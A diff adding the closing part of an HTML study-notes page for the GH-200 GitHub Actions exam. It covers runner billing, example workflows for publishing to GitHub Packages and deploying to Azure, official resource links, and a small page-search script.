+<li><b>Billing:</b> public repos free on standard runners. Private: monthly included minutes, then per-minute. Multipliers Linux 1×, Windows 2×, macOS 10×. Each job rounded up to a whole minute. Self-hosted = no minutes. Control spend with budgets and spending limits. Concurrency caps are fixed by plan, with no setting to change them.</li>
+</ul>
+
+<h3 id="p8-deploy">8.4 Deploy and publish (GitHub Packages, Azure)</h3>
+
+
+<div class="new">The audience profile names GitHub Packages and third-party services, and MS Learn has a "Build and deploy to Azure" module. Your other notes have almost none of this.</div>
+
+<h4 id="p8-61">6.1 Publish to GitHub Packages</h4>
+<pre><code>permissions: { contents: read, packages: write }
+<span class="c"># npm → GitHub Packages</span>
+- uses: actions/setup-node@v4
+  with: { node-version: 20, registry-url: 'https://npm.pkg.github.com' }   <span class="c"># writes .npmrc</span>
+- run: npm ci &amp;&amp; npm publish
+  env: { NODE_AUTH_TOKEN: ${{ secrets.GITHUB_TOKEN }} }
+<span class="c"># container → ghcr.io</span>
+- uses: docker/login-action@v3
+  with: { registry: ghcr.io, username: ${{ github.actor }}, password: ${{ secrets.GITHUB_TOKEN }} }
+- uses: docker/build-push-action@v6
+  with: { push: true, tags: 'ghcr.io/${{ github.repository }}:${{ github.sha }}' }</code></pre>
+<ul><li>npm package name must be scoped to the owner (<code>@org/pkg</code>). Typical trigger: <code>release: types: [published]</code>. A package can be linked to the repo, and "inherit access" from it. Publishing to npmjs.org instead → <code>registry-url: https://registry.npmjs.org</code> + an <code>NPM_TOKEN</code> secret.</li></ul>
+
+<h4 id="p8-62">6.2 Build and deploy to Azure</h4>
+<pre><code>on: { push: { branches: [main] } }
+permissions: { id-token: write, contents: read }
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - run: npm ci &amp;&amp; npm run build
+      - uses: actions/upload-artifact@v4
+        with: { name: app, path: dist }
+  deploy:
+    needs: build
+    runs-on: ubuntu-latest
+    environment: { name: production, url: ${{ steps.web.outputs.webapp-url }} }
+    steps:
+      - uses: actions/download-artifact@v4
+        with: { name: app }
+      - uses: azure/login@v2           <span class="c"># OIDC (preferred) or creds: ${{ secrets.AZURE_CREDENTIALS }}</span>
+        with: { client-id: ..., tenant-id: ..., subscription-id: ... }
+      - id: web
+        uses: azure/webapps-deploy@v3  <span class="c"># or publish-profile: ${{ secrets.AZURE_WEBAPP_PUBLISH_PROFILE }}</span>
+        with: { app-name: my-app, package: . }</code></pre>
+<ul><li>Pattern the exam likes: build once → artifact → deploy job per environment (staging → production) with an <code>environment</code> holding approvals and secrets. For containers: build and push to ACR/GHCR, then <code>azure/webapps-deploy</code> with <code>images:</code> or <code>azure/k8s-deploy</code>. Infrastructure: <code>azure/arm-deploy</code> / Bicep / Terraform in a job before deploy.</li></ul>
+
+</section>
+
+<section id="resources">
+  <h2>Resources</h2>
+  <div class="item">
+  <ul>
+    <li>Free official practice assessment (the best free practice test): learn.microsoft.com/…/github-actions/practice/assessment</li>
+    <li>Official study guide: learn.microsoft.com/…/study-guides/gh-200</li>
+    <li>Microsoft Learn path "Automate your workflow with GitHub Actions": <a href="https://learn.microsoft.com/en-us/training/paths/github-actions/">learn.microsoft.com/en-us/training/paths/github-actions/</a></li>
+    <li>Module "Manage GitHub Actions for the enterprise": <a href="https://learn.microsoft.com/en-us/training/modules/manage-github-actions-enterprise/">learn.microsoft.com/en-us/training/modules/manage-github-actions-enterprise/</a></li>
+    <li>GitHub Actions documentation: <a href="https://docs.github.com/actions">docs.github.com/actions</a></li>
+    <li>Workflow syntax: <a href="https://docs.github.com/actions/writing-workflows/workflow-syntax-for-github-actions">docs.github.com/actions/writing-workflows/workflow-syntax-for-github-actions</a></li>
+    <li>Releasing and maintaining actions: docs.github.com/…/releasing-and-maintaining-actions</li>
+    <li>Exam sandbox (practise the exam interface; link from the official certification page): GHCertDemo.starttest.com</li>
+  </ul>
+  </div>
+</section>
+
+</main>
+</div>
+
+<footer>Compiled 2026-12-09 from the official GH-200 study guide (skills as of January 2026) and the GitHub Actions documentation,
+merged with my quick notes. Limits and defaults change; check docs.github.com before the exam.</footer>
+
+<script>
+  const q = document.getElementById('q');
+  const count = document.getElementById('count');
+  function filter() {
+    const t = q.value.trim().toLowerCase();
+    let shown = 0;
+    document.querySelectorAll('main section').forEach(s => {
+      const items = s.querySelectorAll('.item');
+      let anyVisible = false;
+      items.forEach(n => {
+        const hit = !t || n.textContent.toLowerCase().includes(t);
+        n.classList.toggle('gone', !hit);
+        if (hit) { shown++; anyVisible = true; }
+      });
+      s.querySelectorAll(".qsub").forEach(d => d.classList.toggle("gone", !d.querySelector(".item:not(.gone)")));
+      if (!items.length) anyVisible = !t || s.textContent.toLowerCase().includes(t);
+      s.classList.toggle('gone', !anyVisible);
+    });
+    count.textContent = shown + ' blocks shown';
+  }
+  q.addEventListener('input', filter);
+  document.getElementById('hideWhy').addEventListener('change', e =>
+    document.body.classList.toggle('hide-why', e.target.checked));
+  filter();
+</script>
+</body>
+</html>
